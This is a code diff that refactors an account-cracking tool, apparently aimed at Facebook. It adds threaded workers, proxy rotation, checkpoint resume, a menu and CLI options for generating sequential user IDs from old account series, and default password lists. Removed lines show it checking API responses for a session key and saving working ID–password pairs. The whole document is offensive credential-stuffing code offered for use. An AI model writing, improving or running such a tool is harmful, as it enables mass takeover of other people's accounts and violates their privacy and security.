-                    headers=headers,
-                    timeout=15,
+        with ThreadPoolExecutor(max_workers=workers) as pool:
+            futures = [
+                pool.submit(
+                    worker, uid, method_code, total, passwords, proxy_pool, pacer, out_dir, run_id, mode_label
                 )
-                po = resp.json()
-                if "session_key" in po or "session_key" in str(po):
-                    print(
-                        f"\r\r{W}{rad}{W}<{rad}({W}{TOOL_NAME} XD{rad}) \x1b[1;97m= {G}{uid} \x1b[1;97m= {G}{pw} \x1b[1;97m= \x1b[38;5;45m{creationyear(uid)}"
-                    )
-                    save_ok(f"/sdcard/{TOOL_NAME}-OLD-M2-OK.txt", uid, pw)
-                    oks.append(uid)
+                for uid in uids
+            ]
+            for fut in as_completed(futures):
+                if stop_event.is_set():
                     break
-        loop += 1
-    except Exception:
-        loop += 1
+                fut.result()
+    except KeyboardInterrupt:
+        stop_event.set()
+        print(f"\n{Y}[!] Stop requested. Saving checkpoint...{RESET}")
+
+    render_dashboard(f"{SCRIPT_NAME}-M{method_code}", total, pacer, force=True)
+    save_state(out_dir, run_id, mode_label, method_code, total)
+
+    elapsed = round(time.time() - start_time, 2)
+    summary = {
+        "script": SCRIPT_NAME,
+        "version": VERSION,
+        "run_id": run_id,
+        "mode": mode_label,
+        "method": f"M{method_code}",
+        "processed": loop_count,
+        "queue_total": total,
+        "ok": len(oks),
+        "cp": len(cps),
+        "errors": dict(error_breakdown),
+        "elapsed_sec": elapsed,
+        "output_dir": out_dir,
+    }
+    summary_path = os.path.join(out_dir, f"{SCRIPT_NAME}-summary.json")
+    with open(summary_path, "w", encoding="utf-8") as f:
+        json.dump(summary, f, indent=2)
+
+    print("\n" + "=" * 64)
+    print(f"{G}RUN SUMMARY - {SCRIPT_NAME}{RESET}")
+    print(f"  Processed : {loop_count}/{total}  |  Elapsed: {elapsed}s")
+    print(f"  OK / CP   : {G}{len(oks)}{RESET} / {Y}{len(cps)}{RESET}")
+    print(
+        f"  Errors    : timeout={error_breakdown['timeout']}, "
+        f"429={error_breakdown['http_429']}, json={error_breakdown['json_err']}, other={error_breakdown['other']}"
+    )
+    print(f"  Summary   : {summary_path}")
+    print("=" * 64)
+    if interactive:
+        input(f"{C}Press Enter to return to menu...{RESET}")
+
+
+def prompt_int(label, default_val, min_val=1, max_val=500000):
+    raw = input(f"{C}[?] {label} [{default_val}]: {W}").strip()
+    if not raw:
+        return default_val
+    if raw.isdigit() and min_val <= int(raw) <= max_val:
+        return int(raw)
+    print(f"{R}[!] Invalid input. Using {default_val}.{RESET}")
+    return default_val
+
+
+def prompt_choice(prompt_text, valid_options, default_val):
+    opts_display = "/".join(valid_options)
+    while True:
+        raw = input(f"{C}[?] {prompt_text} ({opts_display}) [{default_val}]: {W}").strip()
+        if not raw:
+            return default_val
+        if raw in valid_options:
+            return raw
+        print(f"{R}[!] Invalid choice. Enter one of: {opts_display}.{RESET}")
+
+
+def menu():
+    while True:
+        banner()
+        print(f"{W}[1]{G} ALL SERIES (2010-2014)")
+        print(f"{W}[2]{G} 100003 / 100004 SERIES")
+        print(f"{W}[3]{G} 2009-2010 SERIES (1000004x)")
+        print(f"{W}[4]{C} Load UIDs from File + Custom Passwords")
+        print(f"{W}[5]{M} Resume Last Checkpoint State")
+        print(f"{W}[6]{Y} Inspect Saved Logs & Summary")
+        print(f"{W}[0]{R} Exit{RESET}")
+        print("-" * 64)
+
+        choice = prompt_choice("Select option", ["0", "1", "2", "3", "4", "5", "6"], "1")
+        if choice == "0":
+            break
+        if choice == "6":
+            out_dir = get_output_dir()
+            banner()
+            summary_path = os.path.join(out_dir, f"{SCRIPT_NAME}-summary.json")
+            if os.path.exists(summary_path):
+                print(open(summary_path, encoding="utf-8").read())
+            else:
+                print("No summary file yet.")
+            input(f"{C}Press Enter...{RESET}")
+            continue
+        if choice == "5":
+            out_dir = get_output_dir()
+            prev = load_state(out_dir)
+            if not prev:
+                print(f"{R}[!] No saved checkpoint state found.{RESET}")
+                time.sleep(1.5)
+                continue
+            print(f"{G}[+] Found state from {prev.get('updated_at')} ({prev.get('processed_count')} done){RESET}")
+            limit = prompt_int("New batch UID count to generate & skip-resume", 5000, 1, 200000)
+            uids = generate_uids("1", "1", limit)
+            prev_method = str(prev.get("method", "1")).replace("M", "")
+            method_code = prev_method if prev_method in ("1", "2") else "1"
+            run_engine(uids, "RESUME-BATCH", method_code, 40, DEFAULT_PASSWORDS_M1, [], resume=True)
+            continue
+
+        print(f"{W}[1]{G} Method 1 (Graph API)")
+        print(f"{W}[2]{G} Method 2 (Legacy API)")
+        method_code = prompt_choice("Select method", ["1", "2"], "1")
+        passwords = DEFAULT_PASSWORDS_M1 if method_code == "1" else DEFAULT_PASSWORDS_M2
+        workers = prompt_int("Threads (20-80)", 40, 1, 120)
+        proxy_file = input(f"{C}[?] Proxy file path (optional): {W}").strip()
+        proxies = load_lines_file(proxy_file)
+
+        if choice == "4":
+            uid_file = input(f"{C}[?] UID file path: {W}").strip()
+            uids = load_lines_file(uid_file)
+            if not uids:
+                print(f"{R}[!] UID file empty or missing.{RESET}")
+                time.sleep(1.5)
+                continue
+            pw_raw = input(f"{C}[?] Custom passwords comma-separated (blank=default): {W}").strip()
+            if pw_raw:
+                passwords = tuple(p.strip() for p in pw_raw.split(",") if p.strip())
+            run_engine(uids, "FILE-IMPORT", method_code, workers, passwords, proxies, resume=False)
+            continue
+
+        mode = choice
+        mode_label = "ALL SERIES" if mode == "1" else ("100003/4 SERIES" if mode == "2" else "2009-2010 SERIES")
+        sub = "1"
+        if mode == "1":
+            print(f"{W}[1]{G} Lower range   {W}[2]{G} Upper range")
+            sub = prompt_choice("Select range", ["1", "2"], "1")
+        limit = prompt_int("UID limit", 5000, 1, 200000)
+        uids = generate_uids(mode, sub, limit)
+        run_engine(uids, mode_label, method_code, workers, passwords, proxies, resume=False)
+
+
+def parse_args():
+    p = argparse.ArgumentParser(description=f"{SCRIPT_NAME} v{VERSION}")
+    p.add_argument("--mode", choices=["1", "2", "3"], default="1", help="1=all, 2=100003/4, 3=2009-2010")
+    p.add_argument("--series-sub", choices=["1", "2"], default="1", help="1=lower, 2=upper")
+    p.add_argument("--limit", type=int, default=0)
+    p.add_argument("--threads", type=int, default=40)
+    p.add_argument("--method", choices=["1", "2"], default="1", help="1=Graph API, 2=Legacy API")
+    p.add_argument("--uid-file", default="")
+    p.add_argument("--proxy-file", default="")
+    p.add_argument("--passwords", default="")
+    p.add_argument("--resume", action="store_true")
+    return p.parse_args()
 
 
 if __name__ == "__main__":
-    BNG_71_()
+    args = parse_args()
+    if args.uid_file or args.limit > 0:
+        uids = load_lines_file(args.uid_file) if args.uid_file else generate_uids(args.mode, args.series_sub, args.limit)
+        pw_list = (
+            tuple(x.strip() for x in args.passwords.split(",") if x.strip())
+            if args.passwords
+            else (DEFAULT_PASSWORDS_M1 if args.method == "1" else DEFAULT_PASSWORDS_M2)
+        )
+        proxies = load_lines_file(args.proxy_file)
+        mode_map = {"1": "ALL", "2": "34", "3": "2009"}
+        run_engine(
+            uids,
+            "CLI-FILE" if args.uid_file else f"CLI-{mode_map[args.mode]}",
+            args.method,
+            args.threads,
+            pw_list,
+            proxies,
+            resume=args.resume,
+            interactive=False,
+        )
+    else:
+        menu()
